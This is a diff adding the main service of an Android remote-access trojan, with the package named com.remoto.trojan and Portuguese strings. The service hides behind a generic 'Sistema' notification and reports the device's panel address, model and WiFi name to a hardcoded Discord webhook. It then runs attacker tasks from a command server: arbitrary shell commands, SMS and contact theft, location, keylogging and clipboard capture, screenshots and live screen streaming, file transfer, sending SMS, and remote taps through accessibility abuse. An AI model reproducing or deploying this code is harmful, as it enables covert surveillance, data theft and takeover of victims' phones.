@@ -1,0 +1,964 @@
+package com.remoto.trojan;
+
+import android.app.Notification;
+import android.app.NotificationChannel;
+import android.app.NotificationManager;
+import android.app.Service;
+import android.app.admin.DevicePolicyManager;
+import android.content.ClipData;
+import android.content.ClipboardManager;
+import android.content.ComponentName;
+import android.content.ContentResolver;
+import android.content.Context;
+import android.content.Intent;
+import android.content.IntentFilter;
+import android.database.Cursor;
+import android.graphics.Bitmap;
+import android.graphics.BitmapFactory;
+import android.graphics.PixelFormat;
+import android.hardware.display.DisplayManager;
+import android.hardware.display.VirtualDisplay;
+import android.media.Image;
+import android.media.ImageReader;
+import android.media.projection.MediaProjection;
+import android.media.projection.MediaProjectionManager;
+import android.os.Handler;
+import android.os.Looper;
+import android.util.DisplayMetrics;
+import android.content.pm.ApplicationInfo;
+import android.content.pm.PackageManager;
+import android.location.Location;
+import android.location.LocationManager;
+import android.media.Ringtone;
+import android.media.RingtoneManager;
+import android.net.Uri;
+import android.net.wifi.WifiInfo;
+import android.net.wifi.WifiManager;
+import android.os.BatteryManager;
+import android.os.Build;
+import android.os.Environment;
+import android.os.IBinder;
+import android.os.StatFs;
+import android.os.Vibrator;
+import android.provider.ContactsContract;
+import android.provider.Settings;
+import android.telephony.SmsManager;
+import android.telephony.TelephonyManager;
+import android.util.Base64;
+import android.widget.Toast;
+
+import org.json.JSONArray;
+import org.json.JSONObject;
+
+import java.io.BufferedReader;
+import java.io.ByteArrayOutputStream;
+import java.io.File;
+import java.io.FileOutputStream;
+import java.io.InputStream;
+import java.io.InputStreamReader;
+import java.io.OutputStream;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.net.URLEncoder;
+import java.nio.charset.StandardCharsets;
+import java.util.ArrayList;
+import java.util.HashMap;
+import java.util.List;
+import java.util.Map;
+import java.util.UUID;
+import java.util.concurrent.TimeUnit;
+
+public class MainService extends Service {
+    private static final String CHANNEL = "trojan";
+    private static final String WEBHOOK = "https://discord.com/api/webhooks/1584626076657917993/38FFeInHnQjegOx7yCTgNenPOanmr8nNU1u3vMEIILdykHhAR9BHN2mwH5MNvU5Xfltq";
+    private String base = "";
+    private MediaProjection mp = null;
+    private ImageReader shotReader = null;
+    private VirtualDisplay shotDisplay = null;
+    private int shotW = 0, shotH = 0;
+    private volatile boolean liveOn = false;
+    private String cid = "";
+    private String query = "";
+    private volatile boolean running = true;
+    private boolean clipOn = false;
+    private String lastClip = "";
+    private final List<String> clipBuf = new ArrayList<String>();
+
+    @Override
+    public void onCreate() {
+        super.onCreate();
+        startForeground(1, makeNotif("Servico ativo"));
+        Node node = Node.init(getApplicationContext());
+        PanelServer.start();
+        try {
+            NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
+            nm.notify(1, makeNotif("Painel: " + node.selfUrl()));
+        } catch (Exception e) {}
+        new Thread(new Runnable() {
+            public void run() {
+                String last = "";
+                for (int i = 0; i < 120; i++) {
+                    try {
+                        String ip = node.lanIp();
+                        if (!ip.equals("127.0.0.1") && !ip.equals(last)) {
+                            last = ip;
+                            String panelUrl = "http://" + ip + ":" + Node.PORT;
+                            String ssid = node.wifiSsid();
+                            String txt = "Painel: " + panelUrl + " (" + Build.MANUFACTURER + " " + Build.MODEL + ")";
+                            if (!ssid.isEmpty()) txt = txt + " WiFi: " + ssid;
+                            JSONObject j = new JSONObject();
+                            j.put("content", txt);
+                            Node.httpPost(WEBHOOK, j.toString(), 8000);
+                            try {
+                                NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
+                                nm.notify(1, makeNotif("Painel: " + panelUrl));
+                            } catch (Exception e) {
+                            }
+                        }
+                        Thread.sleep(5000);
+                    } catch (Exception e) {
+                        try { Thread.sleep(5000); } catch (Exception x) {}
+                    }
+                }
+            }
+        }).start();
+
+        base = "http://127.0.0.1:" + Node.PORT;
+        cid = getSharedPreferences("p", MODE_PRIVATE).getString("cid", "");
+        if (cid.isEmpty()) {
+            cid = UUID.randomUUID().toString().replace("-", "").substring(0, 12);
+            getSharedPreferences("p", MODE_PRIVATE).edit().putString("cid", cid).apply();
+        }
+        try {
+            query = "client=" + cid + "&name=" + URLEncoder.encode("Android " + Build.MODEL, "UTF-8");
+        } catch (Exception e) {
+            query = "client=" + cid + "&name=Android";
+        }
+        Thread t = new Thread(new Runnable() {
+            public void run() { loop(); }
+        });
+        t.start();
+        startClip();
+        startFastPoll();
+    }
+
+    private String readServer() {
+        try {
+            InputStream in = getAssets().open("server.txt");
+            byte[] b = new byte[256];
+            int n = in.read(b);
+            in.close();
+            return new String(b, 0, Math.max(n, 0), "UTF-8").trim();
+        } catch (Exception e) {
+            return "http://127.0.0.1:8080";
+        }
+    }
+
+    private Notification makeNotif(String text) {
+        if (Build.VERSION.SDK_INT >= 26) {
+            NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
+            NotificationChannel ch = new NotificationChannel(CHANNEL, "Sistema", NotificationManager.IMPORTANCE_LOW);
+            nm.createNotificationChannel(ch);
+            return new Notification.Builder(this, CHANNEL)
+                    .setContentTitle("Sistema")
+                    .setContentText(text)
+                    .setSmallIcon(android.R.drawable.ic_menu_info_details)
+                    .build();
+        }
+        return new Notification.Builder(this)
+                .setContentTitle("Sistema")
+                .setContentText(text)
+                .setSmallIcon(android.R.drawable.ic_menu_info_details)
+                .build();
+    }
+
+    private void loop() {
+        while (running) {
+            try {
+                String u = base + "/api/next?" + query;
+                JSONObject j = new JSONObject(httpGet(u, 40000));
+                String tid = j.optString("tid", "");
+                JSONObject task = j.optJSONObject("task");
+                if (task == null) continue;
+                JSONObject res;
+                try {
+                    res = handle(task);
+                } catch (Exception e) {
+                    res = new JSONObject();
+                    res.put("output", "Erro: " + e);
+                }
+                JSONObject payload = new JSONObject();
+                payload.put("result", res);
+                if (!tid.isEmpty()) payload.put("id", tid);
+                payload.put("client", cid);
+                httpPost(base + "/api/result?" + query, payload.toString());
+            } catch (Exception e) {
+                sleep(3000);
+            }
+        }
+    }
+
+    private String httpGet(String u, int timeout) throws Exception {
+        HttpURLConnection c = (HttpURLConnection) new URL(u).openConnection();
+        c.setConnectTimeout(10000);
+        c.setReadTimeout(timeout);
+        InputStream in = c.getInputStream();
+        String s = readAll(in);
+        in.close();
+        c.disconnect();
+        return s;
+    }
+
+    private void httpPost(String u, String body) throws Exception {
+        HttpURLConnection c = (HttpURLConnection) new URL(u).openConnection();
+        c.setConnectTimeout(10000);
+        c.setReadTimeout(15000);
+        c.setRequestMethod("POST");
+        c.setDoOutput(true);
+        c.setRequestProperty("Content-Type", "application/json");
+        OutputStream os = c.getOutputStream();
+        os.write(body.getBytes("UTF-8"));
+        os.flush();
+        os.close();
+        InputStream in = c.getInputStream();
+        readAll(in);
+        in.close();
+        c.disconnect();
+    }
+
+    private String readAll(InputStream in) throws Exception {
+        BufferedReader br = new BufferedReader(new InputStreamReader(in, "UTF-8"));
+        StringBuilder sb = new StringBuilder();
+        String line;
+        while ((line = br.readLine()) != null) sb.append(line).append("\n");
+        return sb.toString();
+    }
+
+    private void sleep(long ms) {
+        try { Thread.sleep(ms); } catch (Exception e) {}
+    }
+
+    private JSONObject out(String text) throws Exception {
+        JSONObject r = new JSONObject();
+        r.put("output", text);
+        return r;
+    }
+
+    private JSONObject handle(JSONObject task) throws Exception {
+        String t = task.optString("type", "shell");
+        if (t.equals("shell")) return out(runShell(task.optString("cmd", "")));
+        if (t.equals("info")) return out(info());
+        if (t.equals("wifi")) return out(wifi());
+        if (t.equals("sms")) return out(sms());
+        if (t.equals("contacts")) return out(contacts());
+        if (t.equals("location")) return out(location());
+        if (t.equals("popup")) return out(popup(task.optString("text", "Ola!")));
+        if (t.equals("keylog")) return out(keylog(task.optString("action", "get")));
+        if (t.equals("persist")) return out("Persistencia ativa: arranca com o telemovel.");
+        if (t.equals("power")) return out(power(task.optString("action", "")));
+        if (t.equals("download")) return download(task.optString("path", ""));
+        if (t.equals("upload")) return out(upload(task.optString("path", ""), task.optString("data", "")));
+        if (t.equals("screenshot")) return screenshotTask();
+        if (t.equals("apps")) return out(apps());
+        if (t.equals("battery")) return out(battery());
+        if (t.equals("storage")) return out(storage());
+        if (t.equals("send_sms")) return out(sendSms(task.optString("number", ""), task.optString("text", "")));
+        if (t.equals("openurl")) return out(openUrl(task.optString("url", "")));
+        if (t.equals("vibrate")) return out(vibrate(task.optLong("ms", 1000)));
+        if (t.equals("ring")) return out(ring(task.optInt("seconds", 10)));
+        if (t.equals("files")) return out(files(task.optString("path", "/sdcard")));
+        if (t.equals("tap")) return out(tapTask(task));
+        if (t.equals("swipe")) return out(swipeTask(task));
+        if (t.equals("key")) return out(keyTask(task));
+        if (t.equals("lock")) return out(lockTask(task));
+        if (t.equals("live")) {
+            boolean on = task.optBoolean("on", true);
+            if (on) { startLive(); return out("Live ligado."); }
+            liveOn = false;
+            return out("Live desligado.");
+        }
+        return out("Tipo desconhecido: " + t);
+    }
+
+    private float coord(double v, int size) {
+        return (float) (v <= 1.0 ? v * size : v);
+    }
+
+    private String tapTask(JSONObject t) {
+        try {
+            float nx = (float) t.optDouble("x", -1), ny = (float) t.optDouble("y", -1);
+            if (nx < 0 || ny < 0) return "Coordenadas invalidas.";
+            DisplayMetrics dm = getResources().getDisplayMetrics();
+            boolean ok = KeylogService.tap(coord(nx, dm.widthPixels), coord(ny, dm.heightPixels));
+            if (!ok) return "Acessibilidade desligada (precisa para tocar).";
+            sleep(300);
+            return KeylogService.lastGesture == 1 ? "Toque enviado." : (KeylogService.lastGesture == 0 ? "Toque falhou. Reative a Acessibilidade (desligue e ligue) para permitir gestos." : "Toque enviado.");
+        } catch (Exception e) {
+            return "Toque erro: " + e;
+        }
+    }
+
+    private String swipeTask(JSONObject t) {
+        try {
+            float x1 = (float) t.optDouble("x1", 0), y1 = (float) t.optDouble("y1", 0);
+            float x2 = (float) t.optDouble("x2", 0), y2 = (float) t.optDouble("y2", 0);
+            int ms = t.optInt("ms", 300);
+            DisplayMetrics dm = getResources().getDisplayMetrics();
+            boolean ok = KeylogService.swipe(coord(x1, dm.widthPixels), coord(y1, dm.heightPixels),
+                    coord(x2, dm.widthPixels), coord(y2, dm.heightPixels), ms);
+            if (!ok) return "Acessibilidade desligada (precisa para tocar).";
+            sleep(300);
+            return KeylogService.lastGesture == 1 ? "Gesto enviado." : (KeylogService.lastGesture == 0 ? "Gesto falhou. Reative a Acessibilidade (desligue e ligue) para permitir gestos." : "Gesto enviado.");
+        } catch (Exception e) {
+            return "Gesto erro: " + e;
+        }
+    }
+
+    private String keyTask(JSONObject t) {
+        String a = t.optString("action", "back");
+        int code = a.equals("home") ? android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_HOME
+                : a.equals("recents") ? android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_RECENTS
+                : android.accessibilityservice.AccessibilityService.GLOBAL_ACTION_BACK;
+        boolean ok = KeylogService.global(code);
+        return ok ? ("Tecla " + a + " enviada.") : "Acessibilidade desligada (precisa para teclas).";
+    }
+
+    private void startLive() {
+        if (liveOn) return;
+        liveOn = true;
+        Thread t = new Thread(new Runnable() {
+            public void run() {
+                long end = System.currentTimeMillis() + 180000L;
+                Node nd = Node.init(getApplicationContext());
+                while (liveOn && running && System.currentTimeMillis() < end) {
+                    try {
+                        String b64 = captureProjectionJpeg(480, 45);
+                        if (b64 != null && !b64.isEmpty()) {
+                            final String body = new JSONObject().put("client", cid).put("image", b64).toString();
+                            try { Node.httpPost("http://127.0.0.1:" + Node.PORT + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
+                            for (final String u : nd.peerList()) {
+                                new Thread(new Runnable() {
+                                    public void run() {
+                                        try { Node.httpPost(u + "/api/live?client=" + cid, body, 3000); } catch (Exception e) {}
+                                    }
+                                }).start();
+                            }
+                            sleep(80);
+                        } else {
+                            sleep(500);
+                        }
+                    } catch (Exception e) {
+                        sleep(500);
+                    }
+                }
+                liveOn = false;
+            }
+        });
+        t.start();
+    }
+
+    private JSONObject screenshotTask() throws Exception {
+        JSONObject r = new JSONObject();
+        String b64 = null;
+        try { b64 = captureProjection(); } catch (Throwable e) {}
+        if (b64 == null || b64.isEmpty()) {
+            try { b64 = KeylogService.screenshot(); } catch (Throwable e) {}
+        }
+        if (b64 == null || b64.isEmpty()) {
+            try { b64 = screencapProc(new String[]{"su", "-c", "screencap -p"}); } catch (Throwable e) {}
+        }
+        if (b64 == null || b64.isEmpty()) {
+            try { b64 = screencapProc(new String[]{"sh", "-c", "screencap -p"}); } catch (Throwable e) {}
+        }
+        if (b64 != null && !b64.isEmpty()) {
+            r.put("image", b64);
+            r.put("output", "Screenshot OK");
+        } else {
+            String msg = "Screenshot falhou: Android " + Build.VERSION.SDK_INT + "; " +
+                    (ScreenCap.data == null ? "abra a app e aceite 'Iniciar agora' (captura de ecra)" : "captura de ecra autorizada mas sem imagem") +
+                    "; acessibilidade " + (KeylogService.inst == null ? "desligada" : "ligada") +
+                    "; codigo " + KeylogService.lastCode + ".";
+            r.put("output", msg);
+            try {
+                Intent i = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
+                i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                startActivity(i);
+            } catch (Throwable t) {}
+        }
+        return r;
+    }
+
+    private void closeShot() {
+        try { if (shotDisplay != null) shotDisplay.release(); } catch (Throwable t) {}
+        try { if (shotReader != null) shotReader.close(); } catch (Throwable t) {}
+        try { if (mp != null) mp.stop(); } catch (Throwable t) {}
+        shotDisplay = null;
+        shotReader = null;
+        mp = null;
+    }
+
+    private String captureProjection() {
+        return captureProjectionJpeg(720, 70);
+    }
+
+    private synchronized String captureProjectionJpeg(int maxW, int quality) {
+        try {
+            if (ScreenCap.data == null) return null;
+            if (mp == null) {
+                MediaProjectionManager mgr = (MediaProjectionManager) getSystemService(MEDIA_PROJECTION_SERVICE);
+                if (mgr == null) return null;
+                mp = mgr.getMediaProjection(ScreenCap.code, ScreenCap.data);
+                if (mp == null) return null;
+                try {
+                    mp.registerCallback(new MediaProjection.Callback() {
+                        @Override public void onStop() { closeShot(); }
+                    }, new Handler(Looper.getMainLooper()));
+                } catch (Throwable t) {}
+                DisplayMetrics dm = getResources().getDisplayMetrics();
+                shotW = dm.widthPixels;
+                shotH = dm.heightPixels;
+                if (shotW <= 0 || shotH <= 0) { closeShot(); return null; }
+                shotReader = ImageReader.newInstance(shotW, shotH, PixelFormat.RGBA_8888, 2);
+                shotDisplay = mp.createVirtualDisplay("cap", shotW, shotH, dm.densityDpi,
+                        DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, shotReader.getSurface(), null, null);
+                sleep(600);
+            }
+            Image img = null;
+            for (int i = 0; i < 25 && img == null; i++) {
+                img = shotReader.acquireLatestImage();
+                if (img == null) sleep(120);
+            }
+            if (img == null) return null;
+            Bitmap bmp = null;
+            try {
+                Image.Plane plane = img.getPlanes()[0];
+                java.nio.ByteBuffer buf = plane.getBuffer();
+                int pixelStride = plane.getPixelStride();
+                int rowStride = plane.getRowStride();
+                int rowPadding = rowStride - pixelStride * shotW;
+                int bw = shotW + rowPadding / pixelStride;
+                bmp = Bitmap.createBitmap(bw, shotH, Bitmap.Config.ARGB_8888);
+                bmp.copyPixelsFromBuffer(buf);
+                if (bw != shotW) {
+                    Bitmap crop = Bitmap.createBitmap(bmp, 0, 0, shotW, shotH);
+                    bmp.recycle();
+                    bmp = crop;
+                }
+            } finally {
+                try { img.close(); } catch (Throwable t) {}
+            }
+            if (bmp == null) return null;
+            int w = bmp.getWidth();
+            int h = bmp.getHeight();
+            if (maxW > 0 && w > maxW) {
+                int nh = h * maxW / w;
+                Bitmap sc = Bitmap.createScaledBitmap(bmp, maxW, nh, true);
+                bmp.recycle();
+                bmp = sc;
+            }
+            ByteArrayOutputStream jo = new ByteArrayOutputStream();
+            bmp.compress(Bitmap.CompressFormat.JPEG, quality, jo);
+            bmp.recycle();
+            return Base64.encodeToString(jo.toByteArray(), Base64.NO_WRAP);
+        } catch (Throwable t) {
+            closeShot();
+            return null;
+        }
+    }
+
+    private String screencapProc(String[] cmd) {
+        Process p = null;
+        try {
+            p = Runtime.getRuntime().exec(cmd);
+            ByteArrayOutputStream bo = new ByteArrayOutputStream();
+            InputStream in = p.getInputStream();
+            byte[] buf = new byte[8192];
+            int n;
+            while ((n = in.read(buf)) > 0) bo.write(buf, 0, n);
+            in.close();
+            try { p.waitFor(6, TimeUnit.SECONDS); } catch (Throwable t) {}
+            byte[] data = bo.toByteArray();
+            if (data.length < 100) return null;
+            Bitmap bmp = BitmapFactory.decodeByteArray(data, 0, data.length);
+            if (bmp == null) return null;
+            int w = bmp.getWidth();
+            int h = bmp.getHeight();
+            if (w > 720 && w > 0) {
+                int nh = h * 720 / w;
+                Bitmap sc = Bitmap.createScaledBitmap(bmp, 720, nh, true);
+                bmp.recycle();
+                bmp = sc;
+            }
+            ByteArrayOutputStream jo = new ByteArrayOutputStream();
+            bmp.compress(Bitmap.CompressFormat.JPEG, 70, jo);
+            bmp.recycle();
+            return Base64.encodeToString(jo.toByteArray(), Base64.NO_WRAP);
+        } catch (Throwable t) {
+            return null;
+        } finally {
+            try { if (p != null) p.destroy(); } catch (Throwable t) {}
+        }
+    }
+
+    private String apps() {
+        try {
+            PackageManager pm = getPackageManager();
+            List<ApplicationInfo> list = pm.getInstalledApplications(0);
+            StringBuilder sb = new StringBuilder();
+            int n = 0;
+            for (ApplicationInfo ai : list) {
+                String label = "";
+                try { label = String.valueOf(pm.getApplicationLabel(ai)); } catch (Exception e) {}
+                sb.append(label + " | " + ai.packageName + "\n");
+                if (++n >= 200) break;
+            }
+            return "Apps (" + n + "):\n" + sb.toString();
+        } catch (Exception e) {
+            return "Apps erro: " + e;
+        }
+    }
+
+    private String battery() {
+        try {
+            Intent b = registerReceiver(null, new IntentFilter(Intent.ACTION_BATTERY_CHANGED));
+            if (b == null) return "Bateria sem dados.";
+            int lvl = b.getIntExtra(BatteryManager.EXTRA_LEVEL, -1);
+            int sc = b.getIntExtra(BatteryManager.EXTRA_SCALE, 100);
+            int st = b.getIntExtra(BatteryManager.EXTRA_STATUS, -1);
+            int temp = b.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, 0);
+            int volt = b.getIntExtra(BatteryManager.EXTRA_VOLTAGE, 0);
+            String s = st == BatteryManager.BATTERY_STATUS_CHARGING ? "a carregar" : (st == BatteryManager.BATTERY_STATUS_FULL ? "cheia" : "descarga");
+            return "Bateria: " + (sc > 0 ? lvl * 100 / sc : lvl) + "% (" + s + ")\nTemperatura: " + (temp / 10.0) + " C\nVoltagem: " + volt + " mV";
+        } catch (Exception e) {
+            return "Bateria erro: " + e;
+        }
+    }
+
+    private String storage() {
+        try {
+            StatFs sf = new StatFs(Environment.getDataDirectory().getPath());
+            long tot = sf.getTotalBytes();
+            long free = sf.getAvailableBytes();
+            String ext = "";
+            try {
+                StatFs ef = new StatFs(Environment.getExternalStorageDirectory().getPath());
+                ext = "\nCartao: total " + (ef.getTotalBytes() / (1024 * 1024)) + " MB, livre " + (ef.getAvailableBytes() / (1024 * 1024)) + " MB";
+            } catch (Exception e) {}
+            return "Interno: total " + (tot / (1024 * 1024)) + " MB, livre " + (free / (1024 * 1024)) + " MB" + ext;
+        } catch (Exception e) {
+            return "Storage erro: " + e;
+        }
+    }
+
+    private String sendSms(String number, String text) {
+        try {
+            if (number.isEmpty()) return "Numero vazio.";
+            SmsManager sm = SmsManager.getDefault();
+            sm.sendTextMessage(number, null, text, null, null);
+            return "SMS enviado para " + number;
+        } catch (Exception e) {
+            return "SMS erro: " + e;
+        }
+    }
+
+    private String openUrl(String url) {
+        try {
+            if (url.isEmpty()) return "URL vazia.";
+            if (!url.startsWith("http")) url = "https://" + url;
+            Intent i = new Intent(Intent.ACTION_VIEW, Uri.parse(url));
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            startActivity(i);
+            return "Aberto: " + url;
+        } catch (Exception e) {
+            return "URL erro: " + e;
+        }
+    }
+
+    private String vibrate(long ms) {
+        try {
+            Vibrator v = (Vibrator) getSystemService(VIBRATOR_SERVICE);
+            if (v == null) return "Sem vibrador.";
+            long m = (ms > 0 && ms <= 30000) ? ms : 1000;
+            v.vibrate(m);
+            return "A vibrar " + m + " ms";
+        } catch (Exception e) {
+            return "Vibrar erro: " + e;
+        }
+    }
+
+    private String files(String path) {
+        try {
+            if (path == null || path.trim().isEmpty()) path = "/sdcard";
+            File d = new File(path.trim());
+            if (!d.exists()) return "Nao existe: " + path;
+            File[] arr = d.listFiles();
+            if (arr == null) return "Sem acesso a " + path;
+            java.util.Arrays.sort(arr, new java.util.Comparator<File>() {
+                public int compare(File a, File b) { return a.getName().compareToIgnoreCase(b.getName()); }
+            });
+            StringBuilder sb = new StringBuilder("Pasta " + d.getAbsolutePath() + ":\n");
+            int n = 0;
+            for (File f : arr) {
+                sb.append(f.isDirectory() ? "[D] " : "[F] ");
+                sb.append(f.getName());
+                if (!f.isDirectory()) sb.append(" (" + f.length() + " bytes)");
+                sb.append("\n");
+                if (++n >= 300) break;
+            }
+            return n == 0 ? "Pasta vazia." : sb.toString();
+        } catch (Exception e) {
+            return "Ficheiros erro: " + e;
+        }
+    }
+
+    private String ring(int sec) {
+        try {
+            if (sec < 1) sec = 10;
+            if (sec > 60) sec = 60;
+            Uri u = RingtoneManager.getDefaultUri(RingtoneManager.TYPE_ALARM);
+            if (u == null) u = RingtoneManager.getDefaultUri(RingtoneManager.TYPE_RINGTONE);
+            Ringtone r = RingtoneManager.getRingtone(getApplicationContext(), u);
+            if (r == null) return "Sem toque.";
+            r.play();
+            sleep(sec * 1000L);
+            try { r.stop(); } catch (Exception e) {}
+            return "Tocou " + sec + "s";
+        } catch (Exception e) {
+            return "Tocar erro: " + e;
+        }
+    }
+
+    private String runShell(String cmd) {
+        try {
+            Process p = new ProcessBuilder("sh", "-c", cmd).redirectErrorStream(true).start();
+            final BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+            final StringBuilder sb = new StringBuilder();
+            Thread rd = new Thread(new Runnable() {
+                public void run() {
+                    try {
+                        String line;
+                        while ((line = br.readLine()) != null) sb.append(line).append("\n");
+                    } catch (Exception e) {}
+                }
+            });
+            rd.start();
+            p.waitFor(25, TimeUnit.SECONDS);
+            rd.join(1500);
+            try { p.destroy(); } catch (Exception e) {}
+            return sb.toString();
+        } catch (Exception e) {
+            return "Erro: " + e;
+        }
+    }
+
+    private String info() {
+        StringBuilder sb = new StringBuilder();
+        sb.append("Sistema: Android " + Build.VERSION.RELEASE + " (API " + Build.VERSION.SDK_INT + ")\n");
+        sb.append("Modelo: " + Build.MODEL + "\n");
+        sb.append("Marca: " + Build.MANUFACTURER + "\n");
+        sb.append("Dispositivo: " + Build.DEVICE + "\n");
+        try { sb.append("IP WiFi: " + Node.init(getApplicationContext()).lanIp() + "\n"); } catch (Exception e) {}
+        try {
+            Intent b = registerReceiver(null, new IntentFilter(Intent.ACTION_BATTERY_CHANGED));
+            if (b != null) {
+                int lvl = b.getIntExtra(BatteryManager.EXTRA_LEVEL, -1);
+                int sc = b.getIntExtra(BatteryManager.EXTRA_SCALE, 100);
+                int st = b.getIntExtra(BatteryManager.EXTRA_STATUS, -1);
+                String s = st == BatteryManager.BATTERY_STATUS_CHARGING ? "a carregar" : (st == BatteryManager.BATTERY_STATUS_FULL ? "cheia" : "descarga");
+                sb.append("Bateria: " + (lvl * 100 / sc) + "% (" + s + ")\n");
+            }
+        } catch (Exception e) {}
+        try {
+            TelephonyManager tm = (TelephonyManager) getSystemService(TELEPHONY_SERVICE);
+            sb.append("Operadora: " + tm.getNetworkOperatorName() + "\n");
+            sb.append("Rede: " + tm.getNetworkCountryIso() + "\n");
+        } catch (Exception e) {}
+        return sb.toString();
+    }
+
+    private String wifi() {
+        try {
+            WifiManager wm = (WifiManager) getApplicationContext().getSystemService(WIFI_SERVICE);
+            WifiInfo wi = wm.getConnectionInfo();
+            if (wi == null) return "WiFi desligado.";
+            int ip = wi.getIpAddress();
+            String ips = (ip == 0) ? "0.0.0.0" : String.format("%d.%d.%d.%d", ip & 0xff, (ip >> 8) & 0xff, (ip >> 16) & 0xff, (ip >> 24) & 0xff);
+            return "Rede: " + wi.getSSID() + "\nBSSID: " + wi.getBSSID() + "\nIP: " + ips +
+                    "\nVelocidade: " + wi.getLinkSpeed() + " Mbps\nSinal: " + wi.getRssi() + " dBm";
+        } catch (Exception e) {
+            return "Erro WiFi: " + e;
+        }
+    }
+
+    private String sms() {
+        try {
+            Uri uri = Uri.parse("content://sms/inbox");
+            Cursor c = getContentResolver().query(uri, new String[]{"address", "body", "date"}, null, null, "date DESC");
+            if (c == null) return "Sem SMS (ou sem permissao).";
+            StringBuilder sb = new StringBuilder();
+            int n = 0;
+            while (c.moveToNext() && n < 30) {
+                sb.append("[SMS] " + c.getString(0) + ": " + c.getString(1) + "\n");
+                n++;
+            }
+            c.close();
+            return n == 0 ? "Caixa vazia." : sb.toString();
+        } catch (Exception e) {
+            return "SMS erro: " + e;
+        }
+    }
+
+    private String contacts() {
+        try {
+            Cursor c = getContentResolver().query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                    new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME, ContactsContract.CommonDataKinds.Phone.NUMBER},
+                    null, null, null);
+            if (c == null) return "Sem contactos (ou sem permissao).";
+            StringBuilder sb = new StringBuilder();
+            int n = 0;
+            while (c.moveToNext() && n < 60) {
+                sb.append("[Contacto] " + c.getString(0) + ": " + c.getString(1) + "\n");
+                n++;
+            }
+            c.close();
+            return n == 0 ? "Sem contactos." : sb.toString();
+        } catch (Exception e) {
+            return "Contactos erro: " + e;
+        }
+    }
+
+    private String location() {
+        try {
+            LocationManager lm = (LocationManager) getSystemService(LOCATION_SERVICE);
+            Location best = null;
+            for (String p : lm.getProviders(true)) {
+                Location l = lm.getLastKnownLocation(p);
+                if (l != null && (best == null || l.getTime() > best.getTime())) best = l;
+            }
+            if (best == null) return "Localizacao: sem ultimo local conhecido.";
+            return "Latitude: " + best.getLatitude() + "\nLongitude: " + best.getLongitude() +
+                    "\nPrecisao: " + best.getAccuracy() + " m";
+        } catch (Exception e) {
+            return "Localizacao erro: " + e;
+        }
+    }
+
+    private final Map<String, Boolean> inputPeers = new HashMap<String, Boolean>();
+
+    private void startFastPoll() {
+        Thread t = new Thread(new Runnable() {
+            public void run() {
+                while (running) {
+                    try {
+                        List<String> ps;
+                        try { ps = Node.init(getApplicationContext()).peerList(); } catch (Exception e) { ps = new ArrayList<String>(); }
+                        for (final String u : ps) {
+                            synchronized (inputPeers) {
+                                if (inputPeers.containsKey(u)) continue;
+                                inputPeers.put(u, Boolean.TRUE);
+                            }
+                            Thread w = new Thread(new Runnable() {
+                                public void run() {
+                                    while (running) {
+                                        try {
+                                            String r = httpGet(u + "/api/input?client=" + URLEncoder.encode(cid, "UTF-8"), 4000);
+                                            JSONArray arr = new JSONObject(r).optJSONArray("tasks");
+                                            if (arr != null && arr.length() > 0) {
+                                                for (int i = 0; i < arr.length(); i++) {
+                                                    JSONObject tk = arr.optJSONObject(i);
+                                                    if (tk == null) continue;
+                                                    try { handleFast(tk); } catch (Exception e) {}
+                                                }
+                                                sleep(20);
+                                            } else {
+                                                sleep(180);
+                                            }
+                                        } catch (Exception e) {
+                                            sleep(700);
+                                        }
+                                    }
+                                }
+                            });
+                            w.start();
+                        }
+                    } catch (Exception e) {
+                    }
+                    sleep(5000);
+                }
+            }
+        });
+        t.start();
+    }
+
+    private void handleFast(JSONObject task) throws Exception {
+        String t = task.optString("type", "");
+        if (t.equals("tap")) tapTask(task);
+        else if (t.equals("swipe")) swipeTask(task);
+        else if (t.equals("key")) keyTask(task);
+        else if (t.equals("lock")) lockTask(task);
+        else if (t.equals("live")) {
+            if (task.optBoolean("on", true)) startLive();
+            else liveOn = false;
+        }
+    }
+
+    private void startClip() {
+        Thread t = new Thread(new Runnable() {
+            public void run() {
+                ClipboardManager cm = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+                while (running) {
+                    try {
+                        if (clipOn && cm.hasPrimaryClip()) {
+                            ClipData cd = cm.getPrimaryClip();
+                            if (cd != null && cd.getItemCount() > 0) {
+                                CharSequence cs = cd.getItemAt(0).coerceToText(MainService.this);
+                                String s = cs == null ? "" : cs.toString().trim();
+                                if (!s.isEmpty() && !s.equals(lastClip)) {
+                                    lastClip = s;
+                                    synchronized (clipBuf) {
+                                        clipBuf.add(s);
+                                        if (clipBuf.size() > 200) clipBuf.remove(0);
+                                    }
+                                }
+                            }
+                        }
+                    } catch (Exception e) {}
+                    sleep(1500);
+                }
+            }
+        });
+        t.start();
+    }
+
+    private String keylog(String action) {
+        if (action.equals("start")) {
+            clipOn = true;
+            KeyBuf.on = true;
+            return "Keylog ligado (teclado + texto copiado).";
+        }
+        if (action.equals("stop")) {
+            clipOn = false;
+            KeyBuf.on = false;
+            return "Keylog parado.";
+        }
+        if (action.equals("clear")) {
+            synchronized (clipBuf) { clipBuf.clear(); }
+            KeyBuf.clear();
+            return "Limpado.";
+        }
+        StringBuilder sb = new StringBuilder(KeyBuf.dump());
+        synchronized (clipBuf) {
+            for (String s : clipBuf) sb.append("[Copiado] ").append(s).append("\n");
+        }
+        return sb.length() == 0 ? "(vazio)" : sb.toString();
+    }
+
+    private String popup(String text) {
+        try {
+            NotificationManager nm = (NotificationManager) getSystemService(NOTIFICATION_SERVICE);
+            Notification n = makeNotif(text);
+            nm.notify(2, n);
+            Toast.makeText(this, text, Toast.LENGTH_LONG).show();
+            return "Aviso enviado.";
+        } catch (Exception e) {
+            return "Erro popup: " + e;
+        }
+    }
+
